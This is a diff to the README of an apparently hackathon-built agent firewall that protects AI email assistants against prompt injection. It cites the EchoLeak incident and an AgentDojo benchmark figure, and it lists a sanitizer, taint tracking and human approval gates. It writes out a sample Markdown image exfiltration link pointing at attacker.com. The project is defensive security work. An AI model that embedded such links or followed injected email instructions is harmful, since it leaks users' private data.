@@ -62,7 +62,7 @@ Employees, founders, and students increasingly grant AI assistants broad permiss
 
 Real world incidents highlight the severity of this threat:
 - **EchoLeak (June 2025):** Researchers at Aim Security disclosed a critical flaw in Microsoft 365 Copilot (**CVE-2025-32711, CVSS 9.3**) where a normal looking email slipped past Microsoft's prompt-injection classifier to exfiltrate data (later mitigated server-side).
-- **AgentDojo Benchmark (NeurIPS 2024):** Across **97 realistic tasks and 629 security test cases**, even adding a secondary attack detector only reduced the attack success rate to **8%**—not zero demonstrating that current standalone prompt defenses are not foolproof.
+- **AgentDojo Benchmark (NeurIPS 2024):** Across **97 realistic tasks and 629 security test cases**, even adding a secondary attack detector only reduced the attack success rate to **8%** not zero demonstrating that current standalone prompt defenses are not foolproof.
 
 **VaultLine** addresses this gap by moving enforcement out of the LLM and into a deterministic, code-level firewall at the tool execution boundary.
 
@@ -70,9 +70,9 @@ Real world incidents highlight the severity of this threat:
 
 ## About VaultLine
 
- We built **VaultLine** (Agent Firewall) that helps AI inbox assistant users stay safe from hidden prompt injection attacks and data leaks by enforcing code-level rules that verify every action against the user's task and track the origin of every address and message.
+ We built **VaultLine** (Agent Firewall) that helps AI inbox assistant users stay safe from hidden prompt injection attacks and data leaks by enforcing code level rules that verify every action against the user's task and track the origin of every address and message.
 
-VaultLine operates strictly on **dummy mailboxes and synthetic data** with zero real personal data[cite: 2, 15]. It demonstrates both **safety** (blocking unauthorized data exfiltration and hijacked tool calls) and **usefulness** (allowing normal workflows to complete smoothly), avoiding naive "block-everything" filters.
+VaultLine operates strictly on **dummy mailboxes and synthetic data** with zero real personal data. It demonstrates both **safety** (blocking unauthorized data exfiltration and hijacked tool calls) and **usefulness** (allowing normal workflows to complete smoothly), avoiding naive "block everything" filters.
 
 ---
 
@@ -81,9 +81,9 @@ VaultLine operates strictly on **dummy mailboxes and synthetic data** with zero 
 - **Dual-Boundary Protection:** Guards both *before* a tool executes (Policy & Permission Gate) and *after* untrusted data returns (Sanitizer & Taint Tagging).
 - **Per-Tool Permission Tiers:** Enforces least privilege across tools (`Tier 0: Read-Only Auto`, `Tier 1: Internal Write Log/Warn`, `Tier 2: External Action HITL/Block`).
 - **Provenance & Taint Tracking:** Marks the conversation state as `TAINTED` once untrusted content is ingested, automatically blocking outbound actions to recipients not present in the original trusted user prompt.
-- **Hidden-Text Sanitizer:** Strips HTML comments, `display:none` / white-on-white CSS, zero-width Unicode characters, and Markdown image exfiltration links (`![x](https://attacker.com?leak=...)`) before the model sees the content.
+- **Hidden Text Sanitizer:** Strips HTML comments, `display:none` / white-on-white CSS, zero width Unicode characters, and Markdown image exfiltration links (`![x](https://attacker.com?leak=...)`) before the model sees the content.
 - **Human-in-the-Loop (HITL) Approval:** Pauses risky outbound tool calls (`send_email` to external domains or containing sensitive keywords) for explicit user approval.
-- **Immutable Audit Logging:** Records timestamp, session ID, tool name, arguments, taint flag, guard decision (`ALLOW` / `BLOCK` / `ASK_HUMAN`), trigger reason, and added latency (ms)[cite: 15].
+- **Immutable Audit Logging:** Records timestamp, session ID, tool name, arguments, taint flag, guard decision (`ALLOW` / `BLOCK` / `ASK_HUMAN`), trigger reason, and added latency (ms).
 - **Side-by-Side Live Red-Team Lab:** Allows judges and developers to inject custom payloads and compare the **Unprotected Agent** vs. **VaultLine-Protected Agent** in real time.
 - **One-Click Policy Switcher:** Toggle between `Strict`, `Balanced`, and `Monitor Only` modes to visualize the security-vs-utility trade-off live.
 
@@ -102,7 +102,7 @@ VaultLine operates strictly on **dummy mailboxes and synthetic data** with zero 
 
 ## Methodology
 
-Our methodology follows an adversarial, measurement-driven loop inspired by **AgentDojo**[cite: 15, 28]:
+Our methodology follows an adversarial, measurement-driven loop inspired by **AgentDojo**:
 
 1. **Baseline Threat Modeling & Harness Setup:**
    - Build a dummy mailbox and document store with **3+ core tools**: `read_email(id)`, `search_emails(query)`, `send_email(to, subject, body)`, and optional `read_doc(filename)`.
@@ -113,10 +113,13 @@ Our methodology follows an adversarial, measurement-driven loop inspired by **Ag
 3. **Layered Defense Implementation:**
    - Introduce **Guard Layer B** (hidden-text stripping + `<untrusted_data>` spotlighting) to break the instruction/data confusion.
    - Introduce **Guard Layer A** (permission tiers + taint tracking + allow-list + HITL gate) to enforce security guarantees in deterministic code even if an injection still fools the LLM.
-4. **Ablation & Utility–Safety Trade-Off Tuning:**
+4. **Ablation & Utility Safety Trade Off Tuning:**
    - Re-run the full benchmark across `Monitor Only`, `Balanced`, and `Strict` modes.
-   - Report **Benign Utility (BU)**, **Utility Under Attack (UA)**, **Targeted Attack Success Rate (ASR)**, and **added latency overhead (ms)** honestly—documenting both blocked attacks and any false positives or residual edge cases.
+   - Report **Benign Utility (BU)**, **Utility Under Attack (UA)**, **Targeted Attack Success Rate (ASR)**, and **added latency overhead (ms)** honestly documenting both blocked attacks and any false positives or residual edge cases.
 
 ---
+## System Architecture
 
+<img width="302" height="855" alt="image" src="https://github.com/user-attachments/assets/b513a5d8-a32d-4b1c-bc14-8e3d7b6a6b86" />
 
+## Tech Stack
